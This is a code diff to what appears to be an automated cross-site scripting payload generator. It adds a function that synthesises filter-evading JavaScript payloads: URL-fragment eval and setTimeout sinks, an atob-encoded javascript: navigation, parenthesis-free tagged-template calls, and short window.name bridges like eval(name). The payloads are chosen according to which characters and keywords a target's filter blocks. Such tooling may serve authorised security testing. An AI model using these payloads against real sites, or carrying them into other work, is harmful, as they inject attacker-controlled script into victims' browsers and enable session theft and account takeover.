@@ -86,6 +86,22 @@ def split_str(target: str, s: str) -> str:
     return target[:k] + s + target[k:]
 
 
+def removed_string_pairs(
+    kw: dict[str, bool], kwv: dict[str, tuple[str, str]]
+) -> list[tuple[str, str]]:
+    """Probe entries the filter provably removed — keyword blocked, probe
+    string sent non-empty, reflected back empty. This is the single shared
+    deletion vocabulary: the composer embeds these strings as splitters
+    (`rsplit`) and the verifier deletes exactly the same strings to build
+    post-filter needles, so both sides reason about the same observed
+    transform instead of maintaining parallel guesses."""
+    return [
+        (n, e)
+        for n, (e, g) in kwv.items()
+        if not kw.get(n, True) and e and g == ""
+    ]
+
+
 def entity_fname(name: str) -> str:
     """Encode ONE random letter of a JS fn name as a decimal char ref
     (`'alert'` -> `'al&#101;rt'`). Valid inside HTML attribute values."""
@@ -451,6 +467,67 @@ def noparens_funcs(
                             f"location={q}java\tscript:{name}{arg_pct}{q}"
                         )
                     break
+
+    return out
+
+
+def fragment_and_bridge_funcs(
+    kw: dict[str, bool],
+    max_len: int | None = None,
+) -> list[str]:
+    """Synthesize URL-fragment (`#`) payloads, short `window.name` bridges,
+    and parenthesis-free tagged-template / `atob` sinks:
+      - `eval(location.hash.slice(1))`       : executes `#alert(1)` (0 `alert` on wire)
+      - `setTimeout(location.hash.slice(1))` : timer sink over URL fragment
+      - `location=location.hash.slice(1)`    : navigates to `#javascript:alert(1)`
+      - `location=location.hash.split`#`[1]` : 0-paren, 0-quote `#` fragment nav
+      - `setTimeout`alert\\x281\\x29``        : 24-char 0-paren, 0-quote, 0-throw call
+      - `location=atob`amF2YXNjcmlwdDphbGVydCgxKQ`` : 0-paren, 0-quote, 0-keyword nav
+      - `eval(name)` / `import(name)` / `location=name` : ultra-short `max_len` bridges
+    """
+    parens = kw.get("parentheses", True) and kw.get("gen_call", True)
+    parens_atom = kw.get("parentheses", True)
+    btick = kw.get("backtick", True)
+    dot_ok = kw.get("dot") is not False
+    eq_ok = kw.get("eq") is not False
+    out: list[str] = []
+
+    short_first = max_len is not None and max_len <= 45
+    if short_first:
+        if parens_atom:
+            out.append("eval(name)")
+            out.append("import(name)")
+        if eq_ok:
+            out.append("location=name")
+
+    if btick:
+        out.append("setTimeout`alert\\x281\\x29`")
+        if eq_ok:
+            out.append("location=atob`amF2YXNjcmlwdDphbGVydCgxKQ`")
+            if dot_ok and kw.get("gen_bracket", True):
+                out.append("location=location.hash.split`#`[1]")
+        if (
+            dot_ok
+            and kw.get("interp", True)
+            and kw.get("braces", True)
+            and kw.get("gen_bracket", True)
+        ):
+            out.append("setTimeout`${location.hash.split`#`[1]}`")
+
+    if parens_atom and dot_ok:
+        out.append("eval(location.hash.slice(1))")
+        out.append("setTimeout(location.hash.slice(1))")
+        if eq_ok:
+            out.append("location=location.hash.slice(1)")
+        if parens:
+            out.append("Function(location.hash.slice(1))()")
+
+    if not short_first:
+        if parens_atom:
+            out.append("eval(name)")
+            out.append("import(name)")
+        if eq_ok:
+            out.append("location=name")
 
     return out
 
